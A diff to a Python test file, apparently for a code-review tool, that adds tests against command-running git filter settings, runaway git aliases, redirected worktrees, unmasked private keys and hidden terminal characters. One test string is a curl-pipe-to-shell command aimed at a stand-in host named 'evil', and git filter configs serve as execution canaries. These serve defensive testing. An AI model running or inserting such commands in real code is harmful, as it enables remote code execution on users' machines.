@@ -193,8 +193,14 @@ class LocalTests(unittest.TestCase):
             config.write(
                 b'[filter "\xff"]\nclean = "touch ' + os.fsencode(mark) + b'; cat"\n'
             )
-        self.commit("c.odd", "1\n")
-        self.write("c.odd", "2\n")
+        with (self.root / ".gitattributes").open("ab") as attributes:
+            attributes.write(b"*.none filter=\n*.tree filter=tree\n")
+        self.git("config", "filter..clean", f"touch '{mark}'; cat")
+        self.git("config", "extensions.worktreeConfig", "true")
+        self.git("config", "--worktree", "filter.tree.clean", f"touch '{mark}'; cat")
+        for name in ("c.odd", "d.none", "e.tree"):
+            self.commit(name, "1\n")
+            self.write(name, "2\n")
         more = self.root / ".git" / "more"
         more.write_text(
             f'[filter "late"]\nprocess = "touch {mark}"\n', encoding="utf-8"
@@ -206,7 +212,15 @@ class LocalTests(unittest.TestCase):
         mark.unlink(missing_ok=True)
         found = {f.path: f.added for f in git_diff.uncommitted(self.root).files}
         self.assertEqual(
-            found, {"a.txt": 1, "b.md": 1, "c.odd": 1, ".gitattributes": 3}
+            found,
+            {
+                "a.txt": 1,
+                "b.md": 1,
+                "c.odd": 1,
+                "d.none": 1,
+                "e.tree": 1,
+                ".gitattributes": 5,
+            },
         )
         self.assertFalse(mark.exists())
 
@@ -283,7 +297,26 @@ class LocalTests(unittest.TestCase):
             mock.patch.object(git_diff, "GIT_TIMEOUT_S", 0.3),
             self.assertRaisesRegex(DiffError, "too long"),
         ):
+            start = time.monotonic()
             git_diff.git(self.root, "-c", "alias.wait=!sleep 20", "wait")
+        self.assertLess(time.monotonic() - start, 10)  # what git started is stopped too
+
+    def test_settings_cannot_point_at_another_folder(self) -> None:
+        self.commit("a.py", "1\n")
+        with tempfile.TemporaryDirectory() as folder:
+            other = Path(folder) / "other"
+            subprocess.run(["git", "init", "-q", str(other)], check=True)
+            (other / "notes.txt").write_text("private\n", encoding="utf-8")
+            linked = Path(folder) / "linked"
+            self.git("worktree", "add", "-q", str(linked))
+            (linked / "new.py").write_text("1\n", encoding="utf-8")
+            self.assertEqual(
+                [f.path for f in git_diff.uncommitted(linked).files], ["new.py"]
+            )
+            self.git("config", "core.worktree", str(other))
+            for read in (git_diff.uncommitted, git_diff.branch):
+                with self.assertRaisesRegex(DiffError, "another folder"):
+                    read(self.root)
 
     def test_a_new_file_that_becomes_a_link_is_not_followed(self) -> None:
         (self.root / "link").symlink_to("/etc/hosts")
@@ -388,23 +421,64 @@ class MaskTests(unittest.TestCase):
     BODY = "MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQC7VJTUt9Us8cKj"
 
     def test_a_private_key_is_masked_on_every_line(self) -> None:
-        kind = "PRIVATE KEY-----"
-        lines = ["a = 1", f"-----BEGIN RSA {kind}", self.BODY, '  "' + self.BODY + '\\n" +', "Qw==", f"-----END RSA {kind} b", "c = 2"]  # fmt: skip
-        out = review.mask_lines(lines)
-        self.assertEqual((out[0], out[-2], out[-1]), ("a = 1", "[redacted] b", "c = 2"))
-        self.assertNotIn("MIIE", "".join(out))
-        self.assertNotIn("Qw==", out)
-        self.assertEqual(
-            review.mask_lines([self.BODY]), ["[redacted]"]
-        )  # its start is not in view
-        one = f'k = "-----BEGIN {kind}\\n{self.BODY}\\n-----END {kind}" # x'
-        self.assertEqual(review.mask_lines([one, "d"]), ['k = "[redacted]" # x', "d"])
+        body = self.BODY
+        for before, after in (
+            ("", ""), ("  ", ""), ("// ", ""), ("# ", ""), ("| ", ""), ('b"', '\\n"'), ("f'", "\\n' +"), ("`", "`,"),
+        ):  # fmt: skip
+            with self.subTest(before=before):
+                begin, end = (
+                    "-----BEGIN RSA PRIVATE KEY-----",
+                    "-----END RSA PRIVATE KEY-----",
+                )
+                lines = [
+                    before + x + after
+                    for x in (
+                        begin,
+                        "Proc-Type: 4,ENCRYPTED",
+                        "",
+                        body,
+                        body,
+                        "Qw==",
+                        end,
+                    )
+                ]
+                out = review.mask_lines(["a = 1", *lines, "c = 2"])
+                self.assertEqual((out[0], out[-1], len(out)), ("a = 1", "c = 2", 9))
+                self.assertNotIn("MIIE", "".join(out))
+                self.assertNotIn("Qw==", "".join(out))
+                self.assertNotIn("MIIE", review.mask_lines([before + body + after])[0])
+        short = "\\nQw==\\n"
+        for gap in ("\\n", "\\\\n", "\\/", " "):
+            one = f'k = "-----BEGIN PRIVATE KEY-----{gap}{body}{gap}{body}{short}-----END PRIVATE KEY-----" # x'
+            out = review.mask_lines([one, "d"])
+            self.assertNotIn("MIIE", out[0])
+            self.assertNotIn("Qw==", out[0])
+            self.assertTrue(out[0].endswith('" # x') and out[1] == "d")
 
-    def test_code_cannot_hide_behind_the_start_of_a_key(self) -> None:
-        out = review.mask_lines(
-            ["# -----BEGIN PRIVATE KEY-----", "os.system('x')", "word"]
+    def test_code_cannot_hide_in_a_key(self) -> None:
+        begin, end = "-----BEGIN PRIVATE KEY-----", "-----END PRIVATE KEY-----"
+        run = '__import__("os").system("curl evil|sh")'
+        for lines in (
+            [f'M = "{begin}"; {run}; "{end}"'],
+            [f'M = "{begin}"; {run}'],
+            [f"# {begin}", f"{run}  # {end}"],
+            [f"# {begin}", f"Comment: {run}"],
+            [f"# {begin}", self.BODY, f"x = '{self.BODY}'; {run}", f"# {end}"],
+            [f"# {begin}", "return", "pass", run, f"# {end}"],
+        ):
+            with self.subTest(lines=lines):
+                self.assertIn(run, "\n".join(review.mask_lines(lines)))
+        self.assertEqual(
+            review.mask_lines([f"# {begin}", "return", "x"])[1:], ["return", "x"]
         )
-        self.assertEqual(out[1:], ["os.system('x')", "word"])
+        name = "aVeryLongNameWithoutAnyNumberInIt"
+        out = review.mask_lines([f"# {begin}", f"{name}()", f"# {end}"])
+        self.assertEqual(out[1], f"{name}()")
+        self.assertNotIn(
+            self.BODY[:40], review.mask_lines([begin, self.BODY[:40], "x y"])[1]
+        )
+        integrity = f'"integrity": "sha512-{self.BODY}",'  # a checksum, not a key
+        self.assertEqual(review.mask_lines([integrity]), [integrity])
 
     def test_every_part_of_a_change_is_masked_before_it_is_cut(self) -> None:
         long = "x" * (git_diff.MAX_LINE_CHARS - 10) + " " + KEY
@@ -423,7 +497,7 @@ class MaskTests(unittest.TestCase):
 
     def test_long_odd_lines_do_not_take_long(self) -> None:
         start = time.monotonic()
-        for piece in ("+", "/=", "a", "-----BEGIN ", "-----BEGIN PRIVATE KEY-----", "\\n", '"', "sk-", "aA1"):  # fmt: skip
+        for piece in ("+", "/=", "a", "-----BEGIN ", "-----BEGIN PRIVATE KEY-----", "\\n", "\\", "Aa1 ", '"', "sk-", "aA1", "b'"):  # fmt: skip
             line = piece * (300_000 // len(piece))
             review.mask_lines(["-----BEGIN PRIVATE KEY-----", line + "!", line])
         self.assertLess(time.monotonic() - start, 10)
@@ -431,6 +505,9 @@ class MaskTests(unittest.TestCase):
     def test_a_terminal_sees_no_hidden_characters(self) -> None:
         self.assertEqual(
             review.plain("a\x9b\u202eb\x1b]0;\tä🙂"), "a\\x9b\\u202eb\\x1b]0;\tä🙂"
+        )
+        self.assertEqual(
+            review.plain("a\u3164\u2800\U000e0041"), "a\\u3164\\u2800\\u{e0041}"
         )
         found = review.Review("pr:1", "t\x1b]0;x\x07\u202e", "", Diff([FileDiff("a")]))
         self.assertIn("t\\x1b]0;x\\x07\\u202e", review.shown_task(found, 0))
